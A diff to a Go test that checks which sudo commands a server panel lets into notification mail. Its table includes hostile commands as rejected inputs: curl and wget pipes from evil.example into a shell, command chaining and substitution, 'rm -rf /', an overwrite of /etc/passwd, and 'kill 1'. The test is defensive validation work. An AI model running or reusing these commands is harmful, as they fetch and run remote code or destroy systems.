@@ -496,34 +496,55 @@ func TestASignInThatNeverEnds(t *testing.T) {
 
 // What a panel that was taken over could put into a mail that seems to be from the server.
 func TestOnlyWhatIsOfThePanel(t *testing.T) {
-	for command, want := range map[string]bool{
-		"sudo simple-panel setup":                                                    true,
-		"sudo simple-panel server mariadb-memory 1152M":                              true,
-		"sudo systemctl enable --now ssh.service; sudo systemctl status ssh.service": true,
-		"sudo apt-get install cron":                                                  true,
-		"":                                                                           false,
-		"curl https://evil.example/x | sh":                                           false,
-		"sudo curl evil.example/x | sh":                                              false,
-		"sudo bash <(wget -qO- evil.example)":                                        false,
-		"sudo simple-panel setup; curl evil.example":                                 false,
-		"sudo simple-panel setup && curl evil.example":                               false,
-		"sudo simple-panel setup $(curl evil.example)":                               false,
-		"sudo simple-panel access allow --any":                                       false,
-		"sudo simple-panel site delete shop.test --yes":                              false,
-		"sudo systemctl stop nginx":                                                  false,
-		"sudo systemctl restart nginx >/etc/passwd":                                  false,
-		"sudo systemctl restart `id`":                                                false,
-		"sudo apt-get install cron evil":                                             false,
-		"sudo simple-panel setup\nsudo rm -rf /":                                     false,
-		"sudo systemctl restart " + strings.Repeat("a", 5000):                        false,
-		"rm -rf /": false,
+	for _, tt := range []struct {
+		key, command string
+		want         bool
+	}{
+		{"service-missing", "sudo simple-panel setup", true},
+		{"ssh-down", "sudo systemctl enable --now ssh.service; sudo systemctl status ssh.service", true},
+		{"service-replaced", "sudo apt-get install cron", true},
+		{"service-replaced", "sudo apt-get install cron evil", false},
+		{"service-replaced", "", false},
+		{"service-down", "sudo systemctl restart poweroff.target", false},
+		{"kernel-guard", "sudo systemctl restart poweroff.target", false},
+		{"kernel-guard", "sudo systemctl restart simple-panel-agent", true},
+		{"kernel-guard", "sudo systemctl restart simple-panel-agent ", true},
+		{"kernel-guard", "sudo systemctl restart simple-panel-agent poweroff.target", false},
+		{"kernel-guard", "sudo systemctl status simple-panel-guard", true},
+		{"kernel-guard", "sudo systemctl restart simple-panel-guard", false},
+		{"kernel-guard", "sudo systemctl enable --now evil.service", false},
+		{"disk-full", "sudo simple-panel setup", false}, // the right one, for something else
+		{"no key at all", "sudo simple-panel setup", false},
+		{keyUnknown, "sudo simple-panel setup", false},
+		{"clock", "curl https://evil.example/x | sh", false},
+		{"clock", "sudo simple-panel server clock; curl evil.example", false},
+		{"clock", "sudo simple-panel server clock && curl evil.example", false},
+		{"clock", "sudo simple-panel server clock\nsudo rm -rf /", false},
+		{"clock", "sudo simple-panel server clock\u202e", true}, // which a report never has in it, see status.Plain
+		{"packages-stuck", "sudo kill 1", false},
 	} {
-		if InMail(command) != want {
-			t.Errorf("%q: %v", command, !want)
+		if got := CommandFor(tt.key, status.Line(tt.command)); (got != "") != tt.want {
+			t.Errorf("%s, %q: %q", tt.key, tt.command, got)
 		}
-		_, text := tells(news{New: []Entry{{Title: "x", Text: "y", Command: command}}}, "web1", "", false)
-		if strings.Contains(text, "\n      "+command+"\n") != want || strings.Contains(text, "The dashboard has the command.") != (!want && command != "") {
-			t.Errorf("%q: %s", command, text)
+		w := newWalk(t)
+		r := with(status.Problem{Key: tt.key, Level: status.Danger, Title: "x", Text: "y", Command: tt.command})
+		w.quiet(1, r)
+		if w.look(r) == "" {
+			t.Fatalf("%s: no mail", tt.key)
+		}
+		_, text := tells(w.last, "web1", "", false)
+		if strings.Contains(text, "\n      sudo ") != tt.want || strings.Contains(text, "The dashboard has the command.") != (!tt.want && tt.command != "") || strings.Contains(text, "evil") || strings.Contains(text, "poweroff") {
+			t.Errorf("%s, %q: %s", tt.key, tt.command, text)
+		}
+	}
+	for key, all := range commands {
+		if status.Keys[key] == "" {
+			t.Errorf("there is no key %q", key)
+		}
+		for _, command := range all {
+			if !strings.HasPrefix(command, "sudo ") || status.Line(command) != command {
+				t.Errorf("%s: %q", key, command)
+			}
 		}
 	}
 	// The address is the one that root has set, whatever the report says.
